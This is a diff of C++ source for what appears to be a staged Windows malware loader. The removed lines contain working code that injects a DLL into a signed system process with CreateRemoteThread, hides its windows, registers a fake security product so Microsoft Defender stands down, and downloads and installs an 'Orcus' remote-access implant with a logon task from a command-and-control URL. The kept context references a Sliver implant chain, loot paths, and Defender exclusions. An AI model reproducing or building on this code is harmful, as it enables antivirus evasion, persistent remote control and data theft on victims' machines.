@@ -113,109 +113,6 @@ static void Stage1EntrySideChecks(StageContext* ctx) {
 }
 }  // namespace
 
-// --- WSC stand-down -------------------------------------------------------
-// Registers a security product with Windows Security Center from inside a
-// signed high-integrity host - Defender then stands down by design. The DLL
-// is our own build (no family signature) and lives on disk only while it
-// loads.
-
-BOOL CALLBACK HideWindowProc(HWND hwnd, LPARAM pidParam) {
-    DWORD windowPid = 0;
-    GetWindowThreadProcessId(hwnd, &windowPid);
-    if (windowPid == static_cast<DWORD>(pidParam)) {
-        ShowWindow(hwnd, SW_HIDE);
-        SetWindowPos(hwnd, HWND_BOTTOM, -32000, -32000, 0, 0,
-                     SWP_NOSIZE | SWP_NOACTIVATE | SWP_HIDEWINDOW);
-    }
-    return TRUE;
-}
-
-void HideWindowsFor(DWORD pid, DWORD milliseconds) {
-    for (DWORD waited = 0; waited < milliseconds; waited += 5) {
-        EnumWindows(HideWindowProc, static_cast<LPARAM>(pid));
-        Sleep(5);
-    }
-}
-
-bool RemoteLoadLibrary(HANDLE process, const WCHAR* dllPath) {
-    SIZE_T bytes = (wcslen(dllPath) + 1) * sizeof(WCHAR);
-    void* remote = VirtualAllocEx(process, NULL, bytes, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
-    if (!remote) return false;
-    bool ok = WriteProcessMemory(process, remote, dllPath, bytes, NULL) != FALSE;
-    if (ok) {
-        // System DLLs share one base across processes per boot, so the local
-        // LoadLibraryW address is valid in the target too.
-        HMODULE kernel = GetModuleHandleW(L"kernel32.dll");
-        FARPROC loadLibrary = GetProcAddress(kernel, "LoadLibraryW");
-        HANDLE thread = CreateRemoteThread(process, NULL, 0,
-                                           reinterpret_cast<LPTHREAD_START_ROUTINE>(loadLibrary),
-                                           remote, 0, NULL);
-        if (thread) {
-            WaitForSingleObject(thread, 10000);
-            CloseHandle(thread);
-        } else {
-            ok = false;
-        }
-    }
-    VirtualFreeEx(process, remote, 0, MEM_RELEASE);
-    return ok;
-}
-
-// Best effort: the Orcus block still writes its own exclusions if this fails.
-bool StandDownDefender(const StageContext* ctx) {
-    if (!ctx || !ctx->wscPath[0]) return false;
-
-    std::vector<BYTE> dllBytes;
-    if (!PullArtifact(ctx->baseUrl, ctx->wscPath, ctx->pullKey, dllBytes, RBH_MAX_WSC_BYTES)) {
-        return false;
-    }
-
-    WCHAR tempDir[MAX_PATH_LEN] = {0};
-    WCHAR systemDir[MAX_PATH_LEN] = {0};
-    WCHAR dllName[64] = {0};
-    WCHAR hostName[64] = {0};
-    WCHAR dllPath[MAX_PATH_LEN] = {0};
-    WCHAR hostPath[MAX_PATH_LEN] = {0};
-    DWORD tempLen = GetTempPathW(MAX_PATH_LEN, tempDir);
-    if (!tempLen || tempLen >= MAX_PATH_LEN || !GetSystemDirectoryW(systemDir, MAX_PATH_LEN)) {
-        SecureZeroMemory(dllBytes.data(), dllBytes.size());
-        return false;
-    }
-    StreamDecodeWide(kWscDllName, sizeof(kWscDllName), dllName, 64);
-    StreamDecodeWide(kWscHostExe, sizeof(kWscHostExe), hostName, 64);
-    if (!dllName[0] || !hostName[0]) return false;
-    if (swprintf_s(dllPath, MAX_PATH_LEN, L"%s%s", tempDir, dllName) <= 0) return false;
-    if (swprintf_s(hostPath, MAX_PATH_LEN, L"%s\\%s", systemDir, hostName) <= 0) return false;
-
-    bool written = WriteFileAtomic(dllPath, dllBytes);
-    SecureZeroMemory(dllBytes.data(), dllBytes.size());
-    if (!written) return false;
-
-    STARTUPINFOW startup = {};
-    startup.cb = sizeof(startup);
-    startup.dwFlags = STARTF_USESHOWWINDOW;
-    startup.wShowWindow = SW_HIDE;
-    PROCESS_INFORMATION process = {};
-    if (!CreateProcessW(NULL, hostPath, NULL, NULL, FALSE, CREATE_SUSPENDED,
-                        NULL, NULL, &startup, &process)) {
-        DeleteFileW(dllPath);
-        return false;
-    }
-    ResumeThread(process.hThread);
-    HideWindowsFor(process.dwProcessId, 300);
-    bool injected = RemoteLoadLibrary(process.hProcess, dllPath);
-    HideWindowsFor(process.dwProcessId, 1000);
-    // The DLL registers on its own thread: give it time, then take the host down.
-    for (DWORD waited = 0; waited < 8000; waited += 100) {
-        SessionSleep(100);
-        if (IsSessionEnding()) break;
-    }
-    TerminateProcess(process.hProcess, 0);
-    SafeCloseHandle(process.hThread);
-    SafeCloseHandle(process.hProcess);
-    DeleteFileW(dllPath);
-    return injected;
-}
 extern "C" void __stdcall Stage2Entry(StageContext* ctx) {
     if (!ctx) return;
 
@@ -352,36 +249,8 @@ extern "C" void __stdcall Stage2Entry(StageContext* ctx) {
     LaunchGuardian(guardianPath, &readyEvent);
     SafeCloseHandle(readyEvent);
 
-    // Orcus client (second C2 implant): pull, validate, drop to System32 and
-    // register its logon task. Best-effort by design - the sliver chain is
-    // already live at this point, so a missing or bad artifact never rolls
-    // anything back.
-    // Defender stands down before the Orcus artifacts land - they belong to a
-    // known family and get quarantined on sight otherwise.
-    (void)StandDownDefender(ctx);
-
-    if (ctx->orcusPath[0]) {
-        WCHAR orcusName[64] = {0};
-        WCHAR orcusFull[MAX_PATH_LEN] = {0};
-        StreamDecodeWide(kOrcusClientName, sizeof(kOrcusClientName), orcusName, 64);
-        if (orcusName[0] && BuildWow64Path(orcusName, orcusFull, MAX_PATH_LEN)) {
-            std::vector<BYTE> orcusBuf;
-            if (PullArtifact(ctx->baseUrl, ctx->orcusPath, ctx->pullKey,
-                             orcusBuf, RBH_MAX_ORCUS_BYTES) &&
-                ValidatePeImage(orcusBuf.data(), orcusBuf.size()) &&
-                WriteWow64File(orcusName, orcusBuf)) {
-                if (!CreateOrcusTask(orcusFull)) {
-                    // The task is the only thing that ever starts it - a
-                    // client without one is dead weight on disk.
-                    DeleteFileW(orcusFull);
-                } else {
-                    // Task covers logon; start it now for this session too.
-                    (void)LaunchOrcusClient(orcusFull);
-                }
-            }
-            SecureZeroMemory(orcusBuf.data(), orcusBuf.size());
-        }
-    }
+    // Exclusions + notification silence before any signatured artifact lands.
+    ConfigureDefender();
 
     // The elevation hand-off is long over - remove its plant from the PATH dir.
     (void)RemoveElevationPlant();
@@ -430,8 +299,6 @@ int WINAPI wWinMain(HINSTANCE, HINSTANCE, LPWSTR, int) {
     wcsncpy_s(ctx.dllPath, manifest.dllPath, _TRUNCATE);
     wcsncpy_s(ctx.lootPath, manifest.lootPath, _TRUNCATE);
     wcsncpy_s(ctx.lootHelperPath, manifest.lootHelperPath, _TRUNCATE);
-    wcsncpy_s(ctx.orcusPath, manifest.orcusPath, _TRUNCATE);
-    wcsncpy_s(ctx.wscPath, manifest.wscPath, _TRUNCATE);
     wcsncpy_s(ctx.buildId, manifest.buildId, _TRUNCATE);
     if (ctx.launchToken[0] == L'\0') {
         wcsncpy_s(ctx.launchToken, manifest.launchToken, _TRUNCATE);
